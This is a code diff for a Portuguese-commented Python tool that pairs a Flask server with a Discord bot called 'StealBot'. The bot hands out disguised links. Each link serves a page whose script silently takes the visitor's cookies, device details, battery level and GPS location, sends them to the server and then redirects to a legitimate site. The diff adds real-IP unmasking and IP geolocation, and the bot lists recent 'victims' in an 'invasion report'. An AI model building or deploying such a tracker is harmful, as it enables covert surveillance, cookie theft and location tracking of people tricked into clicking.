@@ -26,21 +26,22 @@ DESTINOS = {
 app = Flask(__name__)
 db_captures = []
 
-# ==============================================================================
-# PÁGINA ESPIÃ (A Mágica Invisível acontece no JavaScript)
-# ==============================================================================
+# Função para descobrir a cidade/país pelo IP real
+def get_ip_info(ip):
+    try:
+        res = requests.get(f"http://ip-api.com/json/{ip}").json()
+        return f"{res.get('city', 'Desconhecido')}, {res.get('country', 'Desconhecido')}"
+    except: return "Erro ao localizar"
+
 @app.route('/link/<disfarce>')
 def spy_page(disfarce):
     url_destino = DESTINOS.get(disfarce, "https://www.google.com")
-    
-    # Esse HTML é quase vazio, mas tem um script que rouba tudo em background
     return f'''
     <html>
-    <head><title>Loading...</title></head>
+    <head><title>Carregando...</title></head>
     <body style="background:black;">
         <script>
             async function spy() {{
-                // Coleta dados do aparelho
                 let data = {{
                     "disfarce": "{disfarce}",
                     "screen": window.screen.width + "x" + window.screen.height,
@@ -49,20 +50,35 @@ def spy_page(disfarce):
                     "cookies": document.cookie
                 }};
 
-                // Tenta pegar a bateria (se o navegador permitir)
+                // Pega Bateria
                 if (navigator.getBattery) {{
                     let battery = await navigator.getBattery();
                     data.battery = (battery.level * 100) + "%";
                 }}
 
-                // Envia os dados para o servidor em silêncio
-                fetch('/save?data=' + encodeURIComponent(JSON.stringify(data)));
+                // Tenta pegar GPS (Isso vai pedir permissão ao usuário)
+                if (navigator.geolocation) {{
+                    navigator.geolocation.getCurrentPosition(
+                        (pos) => {{
+                            data.lat = pos.coords.latitude;
+                            data.lon = pos.coords.longitude;
+                            sendData(data);
+                        }},
+                        (err) => {{ sendData(data); }},
+                        {{ timeout: 5000 }}
+                    );
+                }} else {{ sendData(data); }}
             }}
 
-            spy().then(() => {{
-                // Após coletar, manda a vítima para o site real instantaneamente
-                window.location.href = "{url_destino}";
-            }});
+            function sendData(data) {{
+                fetch('/save?data=' + encodeURIComponent(JSON.stringify(data))).then(() => {{
+                    window.location.href = "{url_destino}";
+                }});
+            }}
+
+            spy();
+            // Se o GPS demorar, redireciona assim mesmo depois de 6 segundos
+            setTimeout(() => {{ window.location.href = "{url_destino}"; }}, 6000);
         </script>
     </body>
     </html>
@@ -74,8 +90,10 @@ def save_data():
     raw_data = request.args.get('data')
     if raw_data:
         data = json.loads(raw_data)
-        # Adiciona o IP e User-Agent que o servidor já sabe
-        data['ip'] = request.remote_addr
+        # PEGA O IP REAL (Tira a máscara do Railway)
+        real_ip = request.headers.get('X-Forwarded-For', request.remote_addr).split(',')[0]
+        data['ip'] = real_ip
+        data['location'] = get_ip_info(real_ip)
         data['browser'] = request.headers.get('User-Agent')
         db_captures.append(data)
     return jsonify({"status": "ok"})
@@ -87,9 +105,6 @@ def list_captured():
 def run_flask():
     app.run(host='0.0.0.0', port=5000, threaded=True)
 
-# ==============================================================================
-# BOT DO DISCORD
-# ==============================================================================
 class StealBot(commands.Bot):
     def __init__(self):
         intents = discord.Intents.default()
@@ -101,12 +116,8 @@ bot = StealBot()
 @bot.command()
 @commands.is_owner()
 async def steallink(ctx, disfarce: str = None):
-    if disfarce is None or disfarce.lower() not in DESTINOS:
-        key = random.choice(list(DESTINOS.keys()))
-    else:
-        key = disfarce.lower()
-    link = f"{CONFIG['web_url']}/link/{key}"
-    await ctx.send(f"👁️ **Link Espião Gerado:** `{link}`")
+    key = disfarce.lower() if disfarce and disfarce.lower() in DESTINOS else random.choice(list(DESTINOS.keys()))
+    await ctx.send(f"👁️ **Link Espião Atualizado:** `{CONFIG['web_url']}/link/{key}`")
 
 @bot.command()
 @commands.is_owner()
@@ -114,20 +125,17 @@ async def captured(ctx):
     try:
         res = requests.get(f"{CONFIG['web_url']}/captured", timeout=2).json()
         if not res: return await ctx.send("Nenhuma captura.")
-        
         msg = ""
-        for c in res[-5:]: # Últimas 5 vítimas
-            msg += (f"👤 **IP:** `{c['ip']}`\n"
+        for c in res[-5:]:
+            msg += (f"👤 **IP REAL:** `{c['ip']}`\n"
+                    f"📍 **Local:** `{c.get('location', 'Desconhecido')}`\n"
+                    f"🛰️ **GPS:** `{c.get('lat', 'N/A')}, {c.get('lon', 'N/A')}`\n"
                     f"📱 **Aparelho:** `{c['browser'][:30]}...`\n"
                     f"🔋 **Bateria:** `{c.get('battery', 'N/A')}`\n"
-                    f"🖥️ **Tela:** `{c.get('screen', 'N/A')}`\n"
                     f"🌍 **Idioma:** `{c.get('lang', 'N/A')}`\n"
-                    f"🍪 **Cookies:** `{c.get('cookies', 'Vazio')[:50]}...`\n"
                     f"{'-'*20}\n")
-        
         await ctx.send(f"**Relatório de Invasão:**\n{msg}")
-    except:
-        await ctx.send("Erro ao ler dados.")
+    except: await ctx.send("Erro.")
 
 if __name__ == "__main__":
     Thread(target=run_flask, daemon=True).start()
